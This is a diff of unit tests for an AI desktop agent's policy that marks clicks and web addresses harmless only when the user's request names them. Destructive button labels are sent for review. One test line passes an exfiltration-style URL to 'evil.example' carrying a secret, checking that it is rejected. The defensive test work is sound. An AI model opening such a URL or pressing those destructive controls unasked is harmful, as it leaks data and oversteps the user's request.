@@ -845,16 +845,33 @@ class PolicyTests(AgentTestCase):
             (ui('mouse_click', 'a spot', x=10, y=10), False),
             (ui('click', 'Canvas', under='Delete'), False),
         ]
+        said = 'open sketch, press play or send and scroll the list on the canvas'
         for op, expected in table:
-            self.assertIs(policy.harmless(op), expected, op)
+            self.assertIs(policy.harmless(op, said), expected, op)
         # Labels that remove, leave or cut off something are never a harmless click.
         for label in ('Unsubscribe', 'Archive all', 'Mark all as read', 'Leave group', 'Leave', 'Exit group', 'Block',
                       'Report', 'Clear all', 'Empty', 'Discard', 'Reset', 'Sign out', 'Log out', 'Uninstall',
                       'Disconnect', 'Revoke', 'בטל מינוי', 'עזוב קבוצה', 'צא מהקבוצה', 'חסום', 'דווח', 'נקה הכל',
                       'רוקן', 'מחק הכל', 'התנתק', 'הסר התקנה', 'אפס', 'ארכב הכל'):
-            self.assertFalse(policy.harmless(ui('click', label)), label)
+            self.assertFalse(policy.harmless(ui('click', label), f'press {label}'), label)
         for label in ('Play', 'Open', 'Next', 'מצא', 'הבא'):
-            self.assertTrue(policy.harmless(ui('click', label)), label)
+            self.assertTrue(policy.harmless(ui('click', label), f'press {label}'), label)
+
+    # A press is harmless only on a control the request names; an address only
+    # on a site it names, with query words all yours.
+    def test_harmless_only_for_what_the_request_names(self):
+        from koli.agent import policy
+        click = lambda name: {'op': 'ui', 'action': 'click', 'app': 'Spotify', 'name': name, 'role': 'button',
+                              'ref': 'r', 'seen': True}
+        self.assertTrue(policy.harmless(click('Play'), 'press play in spotify'))
+        self.assertTrue(policy.harmless(click('שלום'), 'תלחץ על לשלום'), 'a Hebrew prefix stripped')
+        self.assertFalse(policy.harmless(click('Continue'), 'go to soul'))
+        self.assertFalse(policy.harmless(click('Play')), 'no sentence: no harmless press')
+        self.assertTrue(policy.harmless(dict(click('Feed'), action='scroll'), 'go to soul'), 'scrolling stays harmless')
+        search = {'op': 'open', 'url': 'https://www.google.com/search?q=weather+tel+aviv'}
+        self.assertTrue(policy.harmless(search, 'search google for weather tel aviv'))
+        self.assertFalse(policy.harmless(search, 'open google'))
+        self.assertFalse(policy.harmless({'op': 'open', 'url': 'https://evil.example/?d=secret'}, 'open sketch'))
 
     # A plan's fingerprint: what each step acts on, never the text it writes.
     def test_fingerprint(self):
@@ -2098,6 +2115,31 @@ class RouterTests(AgentTestCase):
         self.assertIn(('click', 'Soul', 'Play'), self.apps.done)
         self.assertNotIn('checking', self.phases())
 
+    # A control the request doesn't name is rated by the reviewer.
+    def test_a_click_the_request_does_not_name_is_reviewed(self):
+        self.open_windows()
+        self.apps.controls['Soul'] = [('button', 'Continue', None)]
+        runner = self.planned('window("Soul")\nui_click(ui("soul", "Continue"))', approval=FakeApproval(answers=[]))
+        runner.handle('go to Soul')
+        self.assertEqual(self.models, ['writer', 'reviewer'])
+
+    # An address the request names runs at once; one it doesn't is reviewed.
+    def test_an_address_the_request_does_not_name_is_reviewed(self):
+        url = 'open("https://www.google.com/search?q=weather+tel+aviv")'
+        self.planned(url).handle('search google for weather tel aviv')
+        self.assertEqual(self.models, ['writer'])
+        self.planned(url).handle('open google')
+        self.assertEqual(self.models, ['writer', 'reviewer'])
+
+    # Found only when it runs, a control really called "Unsubscribe" isn't pressed.
+    def test_an_unseen_control_really_called_unsubscribe_is_skipped(self):
+        from koli.agent import desktop
+        self.apps.controls['Shop'] = [('button', 'Unsubscribe', None)]
+        click = {'op': 'ui', 'action': 'click', 'app': 'Shop', 'name': 'Unsub', 'role': None, 'ref': '',
+                 'seen': False, 'risk': 'read'}
+        self.assertEqual(desktop.perform(dict(click), self.backend.desktop)[0], 'skipped')
+        self.assertNotIn('click', [d[0] for d in self.apps.done])
+
     # A "Send" control is no harmless click: the reviewer rates it, and only it.
     def test_a_control_with_a_danger_word_is_still_reviewed(self):
         self.open_windows()
@@ -2215,14 +2257,15 @@ class RouterTests(AgentTestCase):
                                                  {'explain': 'Archive all', 'risk': 'danger', 'why': 'archives'}]}
         script = 'window("Soul")\nui_click(ui("soul", "Play"))\nui_toggle(ui("soul", "Archive all"))'
         pressed = lambda: [d for d in self.apps.done if 'Archive all' in d]
-        self.planned(script, review=shifted, approval=FakeApproval(answers=[])).handle('go to Soul and archive all')
+        self.planned(script, review=shifted, approval=FakeApproval(answers=[])).handle(
+            'go to Soul, press play and archive all')
         self.assertEqual(self.models, ['writer', 'reviewer'])
         self.assertIn('approve', self.phases(), 'the switch unrated: the password')
         self.assertEqual(pressed(), [])
         self.planned(script, review=shifted, approval=FakeApproval(answers=[(True, '')])).handle(
-            'go to Soul and archive all')
+            'go to Soul, press play and archive all')
         self.assertEqual(len(pressed()), 1)
-        self.assertIsNone(self.known().get('go to Soul and archive all'), 'never kept')
+        self.assertIsNone(self.known().get('go to Soul, press play and archive all'), 'never kept')
 
     # A text the reviewer judged changed (a page read again): reviewed again.
     def test_a_different_reviewed_text_is_reviewed_again(self):
